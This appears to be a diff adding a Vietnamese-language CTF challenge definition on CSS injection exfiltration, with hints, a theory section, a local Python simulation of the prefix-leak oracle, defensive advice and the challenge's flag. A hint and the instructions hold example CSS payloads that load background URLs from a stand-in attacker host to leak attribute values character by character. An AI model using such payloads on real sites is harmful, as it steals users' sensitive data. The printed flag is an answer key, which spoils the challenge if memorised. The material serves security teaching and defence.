@@ -1,0 +1,21 @@
+title: 'CTF-10 Web: CSS Injection Exfiltration'
+description: Không cần JS, dùng CSS attribute selector + @font-face để rò rỉ dữ liệu nhạy cảm từng ký tự.
+difficulty: hard
+category: Web Security
+time_limit_minutes: 70
+order_index: 210
+objectives:
+- Hiểu CSS injection và attribute selector
+- Rò rỉ giá trị attribute qua background URL
+- Khôi phục flag từ data-secret
+hints:
+- input[value^='a']{background:url(//evil/a)}.
+- Mỗi request tới evil tiết lộ 1 tiền tố.
+- Lặp để khôi phục toàn chuỗi.
+instructions: "# CTF-10 — CSS Injection Exfiltration\n\n## Lý thuyết\nKhi chỉ chèn được CSS (CSP chặn JS), ta vẫn rò rỉ dữ liệu: selector\n`[value^=\"X\"]` chỉ khớp khi giá trị bắt đầu bằng `X`; nếu khớp, trình duyệt tải\n`background:url(//attacker/X)` → server kẻ tấn công biết tiền tố. Lặp dần khôi phục chuỗi.\n\n## Khai thác (mô phỏng oracle CSS)\n```bash\npython3 - <<'PY'\nimport string\nSECRET=\"FLAG{css_attribute_exfiltration_no_js}\"\nALPHA=string.ascii_letters+string.digits+\"{}_\"\ndef css_leak(prefix, ch):                 # tra ve True neu SECRET bat dau bang prefix+ch\n    return SECRET.startswith(prefix+ch)\nrec=\"\"\nwhile len(rec)<len(SECRET):\n    for ch in ALPHA:\n        if css_leak(rec, ch):             # tuong duong 1 request toi //evil/<ch>\n            rec+=ch; break\n    else: break\nprint(rec)\nPY\n```\n\n## Phòng thủ\nSanitize/loại bỏ CSS do người dùng nhập; CSP `style-src` chặt; không đặt dữ liệu\nnhạy cảm trong attribute DOM; tách nguồn font/ảnh; dùng nonce cho style hợp lệ.\n"
+flags:
+- description: Rò rỉ secret qua CSS injection
+  value: FLAG{css_attribute_exfiltration_no_js}
+  points: 100
+is_active: true
+max_score: 100
